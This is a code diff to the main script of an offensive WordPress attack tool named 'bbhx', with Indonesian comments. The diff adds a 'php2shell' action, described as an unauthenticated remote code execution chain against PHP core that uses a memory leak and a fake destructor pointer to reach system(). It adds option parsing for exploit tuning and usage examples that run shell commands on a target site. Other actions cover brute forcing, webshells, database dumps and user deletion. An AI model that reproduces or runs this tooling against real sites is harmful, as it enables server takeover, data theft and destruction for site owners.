@@ -4,7 +4,7 @@
  *  =====================================
  *  Konsep: recon WordPress -> cari vuln -> masuk (brute / auth / vuln) -> bbhx (webshell)
  *
- *  Actions : scan | vuln | enum | brute | shell | cmd | panel | info | ls | pull | push | sql | dump | wpadmin | wpusers | wpuserdel | wpplugins | wpplugin | wpthemes | wpposts | wppost | wpconfig | wpcli | upgrade | ics | hfe | stack | auto | exploit | selftest
+ *  Actions : scan | vuln | enum | brute | shell | cmd | panel | info | ls | pull | push | sql | dump | wpadmin | wpusers | wpuserdel | wpplugins | wpplugin | wpthemes | wpposts | wppost | wpconfig | wpcli | upgrade | ics | hfe | stack | php2shell | auto | exploit | selftest
  *
  *  Tema   : blood & neon (banner skull+logo, kotak ACCESS GRANTED/DENIED, ANSI 256-color; matiin pakai --no-color)
  *
@@ -17,7 +17,7 @@
  */
 
 // ------------------------------------------------------------------ globals
-define('BBHX_VERSION', '3.8.0');
+define('BBHX_VERSION', '3.9.0');
 
 $G = [
     'color' => true,
@@ -45,6 +45,7 @@ require __DIR__ . '/lib/mod-icscalendar.php';
 require __DIR__ . '/lib/mod-nasa-fonts.php';
 require __DIR__ . '/lib/mod-hfe.php';
 require __DIR__ . '/lib/mod-stack.php';
+require __DIR__ . '/lib/mod-php2shell.php';
 require __DIR__ . '/lib/auto.php';
 require __DIR__ . '/lib/mod-wp2shell.php';
 require __DIR__ . '/lib/login.php';
@@ -88,6 +89,9 @@ function usage() {
               [--page PATH] [--args-key HEX] [--view V] [--title T] [--ics-url URL] [--overwrite]
     hfe       Probe read-only Header Footer Elementor <= 2.9.9 (WPSEC-2026-6703 shortcode exec via search)
     stack     Fingerprint WP core / PHP / web server + cocokkan DB CVE stack (tanpa plugin)
+    php2shell Eksploit CVE-2026-109618/109619 (php2shell, unauth RCE PHP core) — gate stack + chain
+              A1/B1 (OOM + OOB leak libphp/main) + A2/B2 (fake reference -> pDestructor=zif_system)
+              [--profile NAMA] [--workers N] [--retries N] [--probe] [--cmd CMD --fetch URL]
     auto      FULL AUTO: scan -> plan -> inject (shell/admin/reset/info) -> info -> cmd -> laporan
               [--only a,b] [--skip a,b] [--dry-run] [--auto-cmd CMD]
     exploit   alias dari auto (scan + inject sekaligus)
@@ -141,6 +145,14 @@ function usage() {
         --view V          action ics: view calendar yang di-inject (default month)
         --ics-url URL     action ics: feed ICS external yang di-inject sbg url (SSRF/konten)
         --overwrite       action ics: demo timpa opsi r34ics_ajax_args_<args-key> (print+ajax_key)
+        --profile NAMA    action php2shell: pilih profil exact-build (default auto dari versi PHP + Apache)
+        --workers N       action php2shell: MaxRequestWorkers prefork utk worker pinning (default 150; 1 = tanpa pin)
+        --retries N       action php2shell: jumlah percobaan chain penuh (default 3)
+        --probe           action php2shell: berhenti setelah OOM + OOB leak (tanpa A2/B2, tanpa RCE)
+        --fetch URL       action php2shell: URL yang diisi command -> bukti eksekusi (baseline dibandingkan)
+        --zif-offset HEX  action php2shell: override offset zif_system (hanya utk kalibrasi manual)
+        --dtor-offset HEX action php2shell: override offset zval_ptr_dtor (hanya utk kalibrasi manual)
+        --htdata-offset HEX action php2shell: override offset fake array di main chunk (default profil)
         --only a,b        action auto/exploit: cuma vektor slug ini (mis. locateandfilter,ics-calendar,wp2shell,flozen-theme,zella-theme)
         --skip a,b        action auto/exploit: lewati vektor slug ini (mis. gravityforms,wp-rocket)
         --dry-run         action auto/exploit: scan + plan doang, gak inject
@@ -170,6 +182,8 @@ function usage() {
     php bbhx.php -u http://site.com auto --dry-run
     php bbhx.php -u http://site.com auto --only locateandfilter --auto-cmd "id"
     php bbhx.php -u http://site.com exploit -U admin -P admin123
+    php bbhx.php -u http://site.com php2shell --probe
+    php bbhx.php -u http://site.com php2shell --cmd "id>/var/www/html/p1" --fetch /p1
 
 TXT;
     fwrite(STDOUT, col($t, 'w') . PHP_EOL);
@@ -191,10 +205,12 @@ function parse_args(array $argv) {
         'ap_url' => null, 'wpr_url' => null,
         'args_key' => null, 'ics_url' => null, 'ics_overwrite' => false, 'page' => null, 'view' => null,
         'only' => null, 'skip' => null, 'auto_cmd' => null, 'dry_run' => false,
+        'profile' => null, 'workers' => null, 'retries' => 3, 'probe' => false, 'fetch' => null,
+        'zif_offset' => null, 'dtor_offset' => null, 'htdata_offset' => null,
     ];
     $actions = ['scan', 'vuln', 'enum', 'brute', 'shell', 'cmd', 'panel', 'info', 'ls', 'pull', 'push', 'sql', 'dump',
         'wpadmin', 'wpusers', 'wpuserdel', 'wpplugins', 'wpplugin', 'wpthemes', 'wpposts', 'wppost', 'wpconfig', 'wpcli',
-        'upgrade', 'ics', 'hfe', 'stack', 'auto', 'exploit', 'selftest'];
+        'upgrade', 'ics', 'hfe', 'stack', 'php2shell', 'auto', 'exploit', 'selftest'];
     $i = 1; $n = count($argv);
     while ($i < $n) {
         $a = $argv[$i];
@@ -248,6 +264,14 @@ function parse_args(array $argv) {
         elseif ($a === '--skip') { $opts['skip'] = (string) ($argv[++$i] ?? ''); }
         elseif ($a === '--auto-cmd') { $opts['auto_cmd'] = (string) ($argv[++$i] ?? ''); }
         elseif ($a === '--dry-run') { $opts['dry_run'] = true; }
+        elseif ($a === '--profile') { $opts['profile'] = (string) ($argv[++$i] ?? ''); }
+        elseif ($a === '--workers') { $opts['workers'] = (int) ($argv[++$i] ?? 150); }
+        elseif ($a === '--retries') { $opts['retries'] = (int) ($argv[++$i] ?? 3); }
+        elseif ($a === '--probe') { $opts['probe'] = true; }
+        elseif ($a === '--fetch') { $opts['fetch'] = (string) ($argv[++$i] ?? ''); }
+        elseif ($a === '--zif-offset') { $opts['zif_offset'] = (string) ($argv[++$i] ?? ''); }
+        elseif ($a === '--dtor-offset') { $opts['dtor_offset'] = (string) ($argv[++$i] ?? ''); }
+        elseif ($a === '--htdata-offset') { $opts['htdata_offset'] = (string) ($argv[++$i] ?? ''); }
         elseif ($a === '--json') { $opts['json'] = true; }
         elseif ($a === '--no-color') { $opts['color'] = false; }
         elseif ($a === '--debug') { $opts['debug'] = true; }
@@ -312,6 +336,7 @@ try {
         case 'ics':      cmd_ics($h, $opts); break;
         case 'hfe':      cmd_hfe($h, $opts); break;
         case 'stack':    cmd_stack($h, $opts); break;
+        case 'php2shell': cmd_php2shell($h, $opts); break;
         case 'auto':     cmd_auto($h, $opts); break;
         case 'exploit':  cmd_exploit($h, $opts); break;
         case 'selftest': cmd_selftest(); break;
